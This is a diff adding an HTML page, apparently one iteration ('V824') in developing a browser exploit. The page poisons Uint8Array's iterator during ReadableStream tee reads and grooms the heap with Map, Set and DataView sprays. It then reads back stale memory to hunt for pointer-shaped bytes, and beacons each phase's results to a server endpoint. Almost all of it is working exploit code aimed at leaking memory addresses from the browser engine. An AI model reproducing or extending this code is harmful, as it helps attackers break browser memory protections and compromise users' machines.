@@ -1,0 +1,100 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<meta http-equiv="Cache-Control" content="no-cache, no-store, must-revalidate">
+<title>V824 - Info-Leak via Map/Set/DataView Groom (2-Yield Seed + Map/Set/DataView Groom + 1-Yield Read)</title>
+<style>
+  body { background:#0b0e14; color:#d7e0ea; font-family:ui-monospace,Menlo,monospace; padding:14px; }
+  h1 { color:#58a6ff; font-size:16px; margin:0 0 6px; }
+  p { color:#8b949e; font-size:12px; margin:4px 0 12px; }
+  pre { font-size:12px; white-space:pre-wrap; }
+</style>
+</head>
+<body>
+<h1>V824 - Info-Leak: 2-Yield Seed + Map/Set/DataView Groom + 1-Yield Read</h1>
+<p>Diagnostic only. R1: poison n=2 (real Uint8Array, patternA) -> tee -> read -> cancel. Groom with 8 Maps + 8 Sets + 8 DataViews (128-byte class). R2: poison n=1 (patternG) -> tee -> read -> hexB. Look for pointer-shaped bytes (non-pattern) in R2 hex.</p>
+<pre id="out">starting...</pre>
+<script>
+'use strict';
+var O = document.getElementById('out');
+function say(s) { O.textContent += '\n' + s; }
+function bks(tag, body) {
+  O.textContent += '\n' + tag + ' ' + String(body).slice(0, 120);
+  var u = '/beacon/V824-' + tag + '?d=' + encodeURIComponent(String(body).slice(0, 400)) + '&t=' + Date.now() + '&s=1';
+  try { var x = new XMLHttpRequest(); x.open('GET', u, false); x.send(null); }
+  catch (e) { try { var i = new Image(); i.src = u; } catch (e2) {} }
+}
+function toHex(u8) { if (!u8) return 'null'; var s = ''; for (var i = 0; i < u8.length; i++) s += ('0' + u8[i].toString(16)).slice(-2); return s; }
+function mkSrc(data) { return new ReadableStream({ start: function (c) { try { if (data) c.enqueue(data); c.close(); } catch (e) {} }, pull: function (c) { return Promise.resolve(); } }); }
+function poisonObj(n) { var arr = this, i = 0; return { next: function () { if (i >= n) return { done: true }; i++; return { value: arr, done: false }; } }; }
+var savedTypedIter = Uint8Array.prototype[Symbol.iterator];
+
+async function stale() {
+  var dataA = new Uint8Array(64);
+  for (var i = 0; i < 64; i++) dataA[i] = (i * 13) & 0xff;
+
+  // ROUND 1 - 2-yield seed (no crash expected)
+  bks('T0PRE', 'r1,phase=tee-create');
+  var src1 = mkSrc(dataA);
+  var t1 = src1.tee(); var b1 = t1[0];
+  bks('T1PRE', 'r1,phase=enqueued,size=64');
+  if (savedTypedIter) Uint8Array.prototype[Symbol.iterator] = function () { return poisonObj.call(this, 2); };
+  await new Promise(function (res) { setTimeout(res, 0); });
+  bks('T2PRE', 'r1,phase=2-yield');
+  var hex1 = 'none';
+  try { var r1 = await b1.getReader().read(); hex1 = 'read=' + (r1.done ? 'done' : (r1.value ? r1.value.byteLength : '0')) + ',hex=' + toHex(r1.value) + ',t=' + (r1.done ? 'done' : typeof r1.value); } catch (e) { hex1 = 'read-err=' + String((e && e.message) || e).slice(0, 140); }
+  bks('T2POST', 'r1,phase=tee-read,' + hex1);
+  if (savedTypedIter) Uint8Array.prototype[Symbol.iterator] = savedTypedIter;
+  bks('T3POST', 'r1,phase=tee-cancel');
+  try { await b1.cancel(); } catch (e) {}
+  bks('TDONE1', 'r1,clean');
+
+  // groom: spray Maps + Sets + DataViews (128-byte class)
+  try {
+    var groom = [];
+    for (var g = 0; g < 8; g++) {
+      var m = new Map();
+      m.set('k' + g, g * 37);
+      m.set('v' + g, g * 13);
+      groom.push(m);
+      var s = new Set([g * 7, g * 11, g * 17]);
+      groom.push(s);
+      var dv = new DataView(new ArrayBuffer(128));
+      dv.setUint8(0, g * 5);
+      groom.push(dv);
+    }
+    groom = null;
+    await new Promise(function (res) { setTimeout(res, 5); });
+  } catch (e) {}
+
+  // ROUND 2 - 1-yield (under-yield) over stale slot
+  var dataG = new Uint8Array(64);
+  for (var k = 0; k < 64; k++) dataG[k] = (k * 17 + 200) & 0xff;
+  bks('T0PRE', 'r2,phase=tee-create');
+  var src2 = mkSrc(dataG);
+  var t2 = src2.tee(); var b2 = t2[0];
+  bks('T1PRE', 'r2,phase=enqueued,size=64');
+  if (savedTypedIter) Uint8Array.prototype[Symbol.iterator] = function () { return poisonObj.call(this, 1); };
+  await new Promise(function (res) { setTimeout(res, 0); });
+  bks('T2PRE', 'r2,phase=1-yield');
+  var hex2 = 'none';
+  try { var r2 = await b2.getReader().read(); hex2 = 'read=' + (r2.done ? 'done' : (r2.value ? r2.value.byteLength : '0')) + ',hex=' + toHex(r2.value) + ',t=' + (r2.done ? 'done' : typeof r2.value); } catch (e) { hex2 = 'read-err=' + String((e && e.message) || e).slice(0, 140); }
+  bks('T2POST', 'r2,phase=tee-read,' + hex2);
+  if (savedTypedIter) Uint8Array.prototype[Symbol.iterator] = savedTypedIter;
+  bks('T3POST', 'r2,phase=tee-cancel');
+  try { await b2.cancel(); } catch (e) {}
+  bks('TDONE2', 'r2,done');
+}
+async function run() {
+  bks('BOOT', 'v824-it=1');
+  if (typeof ReadableStream === 'undefined') { bks('ABORT', 'noRS'); return; }
+  bks('READY', 'streams=ok');
+  await stale();
+  bks('DONE', 'it=1,done=1');
+}
+run();
+</script>
+</body>
+</html>
